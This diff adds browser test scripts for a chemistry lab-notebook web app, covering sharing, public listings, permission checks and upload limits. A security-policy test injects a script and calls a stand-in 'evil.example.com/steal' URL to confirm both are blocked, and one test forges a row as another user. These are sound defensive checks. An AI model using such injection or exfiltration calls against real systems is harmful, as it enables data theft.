@@ -1,0 +1,155 @@
+A
+# Ana (institutional e-mail) with a notebook and a finished reaction
+# expect Ana
+(async () => {
+  localStorage.clear();
+  const now = new Date().toISOString();
+  localStorage.setItem('mock-session', JSON.stringify({ user: { id: 'u-ana', email: 'ana@dtu.dk' } }));
+  localStorage.setItem('reactrack-language', 'es');
+  localStorage.setItem('reactrack-notebooks', JSON.stringify([{ id: 'nb-g', name: 'Grupo abierto', prefix: 'G', description: '', created: now, modified: now }]));
+  localStorage.setItem('reactrack-experiments', JSON.stringify([{ id: 'a1', notebookId: 'nb-g', code: 'G-001', title: 'Reacción de Ana', date: '2026-12-01', status: 'done', components: [], attachments: [], created: now, modified: now }]));
+  localStorage.setItem('reactrack-current-notebook', 'nb-g');
+  setTimeout(() => location.reload(), 50);
+  return 'Ana';
+})()
+----
+A
+# Ana shares the notebook with Ben, makes it public; her profile shows her verified domain
+# expect Dominio verificado: ✔ dtu.dk
+# expect "invitations":1
+(async () => {
+  await new Promise(r => setTimeout(r, 2500));
+  await synchronise();
+  window.confirm = () => false; // (do not open the settings window by itself)
+  openShareDialog(findNotebook('nb-g'));
+  await new Promise(r => setTimeout(r, 500));
+  document.getElementById('invite-email').value = 'ben@gmail.com';
+  document.getElementById('btn-invite').click();
+  await new Promise(r => setTimeout(r, 2000));
+  shareDialog.close();
+  openNotebookDialog(findNotebook('nb-g'));
+  notebookForm.elements.visibility.value = 'public';
+  notebookForm.requestSubmit();
+  await new Promise(r => setTimeout(r, 400));
+  await synchronise();
+  const panel = document.getElementById('profile-panel');
+  panel.querySelectorAll('input')[0].value = 'Ana Ruiz';
+  panel.querySelector('.btn-primary').click();
+  await new Promise(r => setTimeout(r, 800));
+  const cloud = await (await fetch('/__cloud?x=' + Math.random())).json();
+  return JSON.stringify({ panel: panel.textContent, invitations: cloud.invitations.length });
+})()
+----
+B
+# Ben (free e-mail service)
+# expect Ben
+(async () => {
+  localStorage.clear();
+  localStorage.setItem('mock-session', JSON.stringify({ user: { id: 'u-ben', email: 'ben@gmail.com' } }));
+  localStorage.setItem('reactrack-language', 'es');
+  setTimeout(() => location.reload(), 50);
+  return 'Ben';
+})()
+----
+B
+# Ben joins, writes a finished reaction in the public group notebook: it is NOT announced as public
+# expect "role":"member"
+# expect "publicNote":false
+# expect Sin dominio verificado
+(async () => {
+  await new Promise(r => setTimeout(r, 2500));
+  document.querySelector('#sidebar-invitation-list .btn-primary').click();
+  await new Promise(r => setTimeout(r, 2500));
+  const now = new Date().toISOString();
+  experiments.push({ id: 'b1', notebookId: 'nb-g', code: 'G-002', title: 'Reacción de Ben', date: '2026-12-02', status: 'done', components: [], attachments: [], created: now, modified: now });
+  saveExperiments();
+  await synchronise();
+  openEditor(structuredClone(experiments.find(e => e.id === 'b1')));
+  await new Promise(r => setTimeout(r, 400));
+  const publicNote = !document.getElementById('public-note').hidden;
+  document.getElementById('btn-back').click();
+  const panel = document.getElementById('profile-panel');
+  panel.querySelectorAll('input')[0].value = 'Ben B';
+  panel.querySelector('.btn-primary').click();
+  await new Promise(r => setTimeout(r, 800));
+  return JSON.stringify({ role: notebookRole('nb-g'), publicNote, panel: panel.textContent, err: syncError });
+})()
+----
+B
+# In Discover: only Ana's own reaction (Ben's work is not published by Ana), with her verified domain
+# expect "codes":["G-001"]
+# expect ✔ dtu.dk
+# expect-not Reacción de Ben
+(async () => {
+  document.querySelector('[data-view="view-discover"]').click();
+  await new Promise(r => setTimeout(r, 900));
+  const { data } = await syncClient.rpc('discover', { search: '', author: null, max_rows: 60 });
+  return JSON.stringify({ codes: data.map(r => r.data.code), cards: document.getElementById('discover-list').textContent });
+})()
+----
+A
+# The owner of a notebook cannot write a reaction "by" someone who is not in it; she can edit a member's one
+# expect "forged":"42501"
+# expect "memberEdit":null
+(async () => {
+  const now = new Date().toISOString();
+  const forged = await syncClient.from('items').upsert([{ user_id: 'u-carla', kind: 'experiment', id: 'fake',
+    data: { notebookId: 'nb-g', title: 'Falsa' }, deleted: false, modified: now }], { onConflict: 'user_id,kind,id' });
+  const cloud = await (await fetch('/__cloud?x=' + Math.random())).json();
+  const benRow = cloud.items.find(i => i.id === 'b1');
+  const memberEdit = await syncClient.from('items').upsert([{ ...benRow, data: { ...benRow.data, notes: 'revisado' }, modified: now }], { onConflict: 'user_id,kind,id' });
+  return JSON.stringify({ forged: forged.error?.code ?? null, memberEdit: memberEdit.error?.code ?? null });
+})()
+----
+B
+# Files over 50 MB are refused with a clear message; limits explained in words
+# expect Demasiado grande para añadirlo
+# expect "added":0
+# expect "daily":"Has llegado al límite diario
+(async () => {
+  openEditor(structuredClone(experiments.find(e => e.id === 'b1')));
+  await new Promise(r => setTimeout(r, 300));
+  let told = '';
+  window.alert = (text) => { told = text; };
+  const before = current.attachments.length;
+  addAttachments([new File([new Uint8Array(51 * 1024 * 1024)], 'enorme.zip')], 'photo');
+  const added = current.attachments.length - before;
+  window.confirm = () => true;
+  document.getElementById('btn-back').click();
+  return JSON.stringify({ told, added, daily: friendlyError({ message: 'daily limit reached (20 per day)' }) });
+})()
+----
+A
+# Security policy: injected code does not run, data cannot be sent elsewhere; the structure editor and RDKit still work
+# expect "injected":false
+# expect "scriptBlocked":true
+# expect "evilBlocked":true
+# expect "jsme":"Oc1ccccc1"
+# expect "rdkit":true
+# expect "otherViolations":[]
+(async () => {
+  const violations = [];
+  document.addEventListener('securitypolicyviolation', e => violations.push(e.effectiveDirective + ' ' + e.blockedURI));
+  // 1) code hidden in the page (as if it came inside a shared reaction)
+  const script = document.createElement('script');
+  script.textContent = 'window.__injected = true';
+  document.body.append(script);
+  await new Promise(r => setTimeout(r, 200));
+  const scriptBlocked = violations.some(v => v.startsWith('script-src'));
+  // 2) sending data to another website
+  let evilBlocked = false;
+  try { await fetch('https://evil.example.com/steal'); } catch (e) { /* refused */ }
+  await new Promise(r => setTimeout(r, 300)); // (the browser reports it a moment later)
+  evilBlocked = violations.some(v => v.startsWith('connect-src'));
+  violations.length = 0;
+  // 3) our own big libraries must still load
+  let jsme = false, rdkit = false;
+  // draw phenol in the structure editor (in its own frame) and get it back
+  const answer = openStructureEditor('c1ccccc1O');
+  await new Promise(r => setTimeout(r, 3000));
+  document.getElementById('btn-structure-ok').click();
+  jsme = await answer;
+  try { const module = await loadRDKit(); rdkit = typeof module.get_mol === 'function'; } catch (e) {}
+  await new Promise(r => setTimeout(r, 500));
+  return JSON.stringify({ injected: !!window.__injected, scriptBlocked, evilBlocked, jsme, rdkit, otherViolations: violations });
+})()
